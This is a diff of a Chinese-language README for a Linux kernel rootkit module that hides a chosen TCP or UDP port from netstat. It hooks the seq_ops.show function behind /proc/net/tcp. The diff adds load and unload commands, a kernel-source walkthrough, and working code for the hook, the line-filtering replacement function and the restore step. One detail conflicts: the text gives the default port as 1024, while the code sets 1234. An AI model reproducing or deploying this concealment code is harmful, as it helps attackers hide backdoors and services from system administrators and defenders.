@@ -1,5 +1,30 @@
 # 用vfs_hook的方式隐藏端口
 
+## 功能
+
+功能是隐藏指定的tcpv4端口，不过只要改一个地方就可以隐藏tcpv6的端口，只要改2个地方就可以隐藏udp v4或者udp v6的端口。
+
+方法见注释：
+
+```
+const char proc_file[]= "/proc/net/tcp"; //you can change tcp to tcp6 or udp or udp6
+#define AFINFO struct tcp_seq_afinfo  //use this for tcp/tcp6
+//#define AFINFO struct udp_seq_afinfo  //use this for udp/udp6
+```
+
+## 使用
+
+#### 加载hook
+```
+sudo insmod rootkit.ko port=22
+```
+注：可以用内核模块参数指定端口，如果不指定，默认为1024端口。
+
+#### 卸载hook 
+```
+sudo rmmod rootkit.ko
+```
+
 ## 思路
 
 ### 先分析netstat的过程
@@ -40,7 +65,7 @@ open("/proc/net/nr", O_RDONLY)          = -1 ENOENT (No such file or directory)
    4: 0100007F:0277 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 46785 1 ffff9fd88d7a87c0 100 0 0 10 0                     
    5: 0100007F:0019 00000000:0000 0A 00000000:00000000 00:00000000 00000000     0        0 47700 1 ffff9fd88e2d0000 100 0 0 10 0
 ```
-比如其中第5行的00000000:0016 （十六进制）就是监听在0.0.0.0这个地址和22端口。
+比如其中第5行的00000000:0016 （十六进制）就是表示监听在0.0.0.0这个地址和22端口。
 
 目前的hook思路是，用filp_open打开这个文件，获得文件对应的file_operations，hook掉其中的read, 相关结构体如下：
 
@@ -68,6 +93,8 @@ struct file_operations {
 ```
 
 不过这样hook比较麻烦，难以精确匹配和移除文件件中的某一行。 所以现在的思路是，看看read函数中调用的函数有没有更好的hook点。 
+
+现在需要知道file_operation中的read指向的函数是哪个。
 
 先阅读一下内核源码，看/proc/net/tcp这个文件是怎么注册的。关键代码如下：
 ###### net/ipv4/tcp_ipv4.c
@@ -459,12 +486,132 @@ EXPORT_SYMBOL(tcp_seq_open);
 ```
 tcp_seq_open函数中调用了seq_open_net，seq_open_net中调用了seq_open_net，seq_open_net中调用了__seq_open_private,后者又调用了seq_open。
 
-而前面提到的seq_file结构体正是在seq_open里面kzalloc分配，并赋值给file->private_data的。 而seq_file结构体的ops是由tcp_seq_open通过`struct tcp_seq_afinfo *afinfo = PDE_DATA(inode);`获得tcp_seq_afinfo，再通过`seq_open_net(inode, file, &afinfo->seq_ops,sizeof(struct tcp_iter_state)); `传给seq_open_net最终传给seq_open，并赋值的。  
+而前面提到的seq_file结构体正是在seq_open里面kzalloc分配，并赋值给file->private_data的。 而seq_file结构体的op (前面的m->op)是由tcp_seq_open通过`struct tcp_seq_afinfo *afinfo = PDE_DATA(inode);`获得tcp_seq_afinfo，再通过`seq_open_net(inode, file, &afinfo->seq_ops,sizeof(struct tcp_iter_state)); `传给seq_open_net最终传给seq_open，并赋值的。  
 
 所以，想要hook前面说的m->op->show，只要hook PDE_DATA(inode)->seq_ops->show就可以了。
 
-现在还有一个问题是怎么获得inode, 相关代码如下：
+现在还有一个问题是怎么获得inode, 相关结构体如下：
+
+###### include/linux/fs.h
+```
+struct file {
+	union {
+		struct llist_node	fu_llist;
+		struct rcu_head 	fu_rcuhead;
+	} f_u;
+	struct path		f_path;
+	struct inode		*f_inode;	/* cached value */
+	const struct file_operations	*f_op;
+        .....
+}
+```
+###### include/linux/path.h
+
+```
+struct path {
+	struct vfsmount *mnt;
+	struct dentry *dentry;
+};
+```
+###### include/linux/dcache.h
+```
+struct dentry {
+	/* RCU lookup touched fields */
+	unsigned int d_flags;		/* protected by d_lock */
+	seqcount_t d_seq;		/* per dentry seqlock */
+	struct hlist_bl_node d_hash;	/* lookup hash list */
+	struct dentry *d_parent;	/* parent directory */
+	struct qstr d_name;
+	struct inode *d_inode;		/* Where the name belongs to - NULL is
+					 * negative */
+	unsigned char d_iname[DNAME_INLINE_LEN];	/* small names */
+
+	/* Ref lookup also touches following */
+	struct lockref d_lockref;	/* per-dentry lock and refcount */
+	const struct dentry_operations *d_op;
+	struct super_block *d_sb;	/* The root of the dentry tree */
+	unsigned long d_time;		/* used by d_revalidate */
+	void *d_fsdata;			/* fs-specific data */
+
+	union {
+		struct list_head d_lru;		/* LRU list */
+		wait_queue_head_t *d_wait;	/* in-lookup ones only */
+	};
+	struct list_head d_child;	/* child of parent list */
+	struct list_head d_subdirs;	/* our children */
+	/*
+	 * d_alias and d_rcu can share memory
+	 */
+	union {
+		struct hlist_node d_alias;	/* inode alias list */
+		struct hlist_bl_node d_in_lookup_hash;	/* only for in-lookup ones */
+	 	struct rcu_head d_rcu;
+	} d_u;
+};
+```
+
+可以看到从filp->f_path.dentry->d_inode可以获得inode。 （另外，注意file结构体里面直接就有个inode指针(filp->inode)，经测试，指向的东西和filp->f_path.dentry->d_inode是一样的， 但是注释里说这个是cached value，不知道是不是意味着这个值可能不够新？或者有时直接就是空？稳妥起见还是用filp->f_path.dentry->d_inode吧。） （经测试，直接用filp->inode也是可以成功的）
 
 
-最终的关键代码如下：
+## 代码分析 
+
+最终hook代码如下：
+
+```
+static int lkm_init(void){
+        struct file *filp;
+        AFINFO *afinfo;
+
+        filp = filp_open(proc_file,O_RDONLY, 0);
+        if(IS_ERR(filp)){
+                printk("vfs hook failed\n");
+        }
+        else{
+                printk("vfs hook succ\n");
+                afinfo = PDE_DATA(filp->f_path.dentry->d_inode);
+                real_seq_show = afinfo->seq_ops.show;
+                p_seq_show=&afinfo->seq_ops.show;
+                afinfo->seq_ops.show = hacked_seq_show;
+                filp_close(filp, 0);
+        }
+    return 0;
+}
+
+```
+过程：1.filp_open打开文件 2.从filp->f_path.dentry->d_inode 获得inode，从inode用PDE_DATA宏获得afinfo，把afinfo->seq_ops.show hook成自己的hacked_seq_show,hook前记住原来的afinfo->seq_ops.show（保存为real_seq_show）。
+
+hacked_seq_show函数如下：
+```
+int hacked_seq_show(struct seq_file *seq, void *v){
+	int ret;
+	char buf[10];
+	int count_before,count_after;
+	snprintf(buf, sizeof(buf), ":%04X", port);
+	count_before=seq->count;
+	ret = real_seq_show(seq, v);
+	count_after=seq->count;
+	//printk("count=%d\n",(int)seq->count);
+	if(strnstr(seq->buf + count_before, buf, count_after-count_before)){
+		seq->count = count_before;
+	}
+	return ret;
+}
+```
+主要思路：1.调用real_seq_show 2.记录下调用real_seq_show前的buffer大小count_before，和调用后的buffer大小count_after。 3. 用strnstr在real_seq_show刚才填的字符串中查找要掩藏的端口（%04X格式，前面加个冒号），如果找到了就把刚才填的东西整个删掉。
+
+卸载的代码：
+```
+	if(real_seq_show&&p_seq_show){
+		*p_seq_show=real_seq_show;
+		printk("hook removed\n");
+	}
+```
+只要在hook时记录还原时候要用到的内存地址p_seq_show，在卸载时直接把它改回real_seq_show就可以了。
+
+内核模块参数：
+```
+int port=1234;
+module_param(port, int, 0644);
+```
+用module_param宏即可。
 
